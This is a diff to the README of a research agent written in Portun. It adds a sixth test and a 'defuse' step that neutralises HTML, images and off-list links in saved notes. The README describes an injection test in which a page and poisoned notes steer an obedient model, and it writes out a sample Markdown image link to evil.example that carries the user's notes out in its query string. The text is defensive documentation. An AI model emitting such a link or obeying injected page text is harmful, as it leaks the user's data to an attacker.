@@ -36,7 +36,7 @@ the notes. Every page and the saved notes are sent to the provider.
 
 | File | What it is |
 |---|---|
-| `main.portun` | the agent, with five `test` blocks |
+| `main.portun` | the agent, with six `test` blocks |
 | `sources.txt` | the pages it may read; only you write this file |
 | `notes_store.py` | one Python function, `exists`, declared in `main.portun` |
 | `portun.toml` | lists `re` as a pure module (used to strip markup); no real model by default |
@@ -68,7 +68,7 @@ name more pages. `portun check naive.portun` prints what is in `naive.expected`.
 
 ## Tests
 
-`portun test main.portun` runs the five test blocks with a scripted model. The attack test is
+`portun test main.portun` runs the six test blocks with a scripted model. The attack test is
 `tests/examples/test_research_agent.py`: a page with an injection, notes poisoned by an
 earlier run and a model that obeys the attacker, with a fake web and a fake disk. It checks
 in the recorded requests and in the audit log that no request went anywhere else and that
@@ -80,4 +80,10 @@ only `notes.md` was written.
   requests go.
 - The notes can be wrong or hostile: they are whatever the pages and the model produced.
   Read them as you would read the pages.
+- Before the notes are saved, `defuse` takes the force out of what a viewer would act on:
+  HTML, images, link definitions, and links to pages that are not in `sources.txt`. The
+  words and the addresses stay as text. Without it a model that obeys a page could put
+  `![x](https://evil.example/c.png?d=<your notes>)` into the notes, and a Markdown viewer
+  that loads remote images would send them. Portun does not see what another program does
+  with a file; this step is part of the plan, not of the language.
 - One page that fails to load stops the run.
